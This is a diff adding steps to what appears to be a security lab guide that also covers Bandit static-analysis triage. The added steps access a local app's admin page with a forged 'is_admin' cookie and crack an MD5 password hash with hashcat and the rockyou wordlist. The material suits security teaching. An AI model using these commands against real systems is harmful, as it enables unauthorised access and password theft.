@@ -570,6 +570,26 @@ print(urllib.request.urlopen(req).read())
 EOF
 ````
 
+* A5 commands to use :
+
+````bash
+B=http://127.0.0.1:5000
+curl -s -b "is_admin=1" $B/admin/users
+````
+
+Compare the hash value obtained to the result of :
+
+````bash
+echo -n "admin123" | md5sum
+````
+
+OR guess by brute-force attack:
+
+````bash
+echo '0192023a7bbd73250516f069df18b500' > hash.txt
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
+````
+
 **Reading the Bandit output:** alerts 1 and 2 are import-level warnings (Low); they point at risky modules, and the real danger is at the calls in alerts 9 and 10. Triage means grouping alerts like this, not counting them.
 
 ---
